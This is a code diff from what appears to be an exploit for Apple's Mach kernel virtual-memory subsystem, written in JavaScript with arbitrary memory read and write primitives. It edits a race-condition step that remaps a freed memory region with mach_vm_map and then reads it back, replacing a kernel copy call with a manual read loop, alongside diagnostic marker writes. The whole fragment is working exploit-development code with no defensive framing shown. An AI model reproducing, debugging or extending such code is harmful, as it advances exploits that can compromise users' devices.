@@ -422,7 +422,7 @@
   let MACH_VM_WRITE = func_resolve("mach_vm_write");
   let MACH_VM_READ = func_resolve("mach_vm_read");
   let MACH_VM_COPY = func_resolve("mach_vm_copy");
-  uwrite64(_marker_surface + 0x3F38n, MACH_VM_READ); // DIAG: resolved address
+  uwrite64(_marker_surface + 0x3F38n, MACH_VM_COPY); // DIAG: MACH_VM_COPY resolved address
   let MMAP = func_resolve("mmap");
   let MLOCK = func_resolve("mlock");
   let MUNLOCK = func_resolve("munlock");
@@ -777,14 +777,16 @@
     uwrite64(race_sync_ptr, 1n);
     uwrite64(_marker_surface + 0x3F18n, 0x444d523000000000n); // "DMR0" - before wait
     cmp8_wait_for_change(race_sync_ptr, 1);
-    // Free thread did mach_vm_map - free_target now has remapped data
+    // Free thread did mach_vm_map(OVERWRITE) - free_target now remapped
     uwrite64(_marker_surface + 0x3F18n, 0x444d523100000000n); // "DMR1" - free thread done
 
-    // Use mach_vm_copy: kernel-side copy from remapped free_target to buffer
+    // Read from free_target (same VA as pc_address, now remapped by free thread)
+    // After OVERWRITE, kernel replaces the mapping - TLB should be coherent
     let read_addr = free_target + 0x3f00n + offset;
-    kr = mach_vm_copy(mach_task_self(), read_addr, size, buffer);
-    uwrite64(_marker_surface + 0x3F28n, kr); // DIAG: mach_vm_copy kr
-    uwrite64(_marker_surface + 0x3F18n, 0x444d523200000000n); // "DMR2" - kernel copy done
+    for (let i = 0n; i < size; i += 8n) {
+      uwrite64(buffer + i, uread64(read_addr + i));
+    }
+    uwrite64(_marker_surface + 0x3F18n, 0x444d523200000000n); // "DMR2" - read complete
 
     // Restore local mapping
     kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
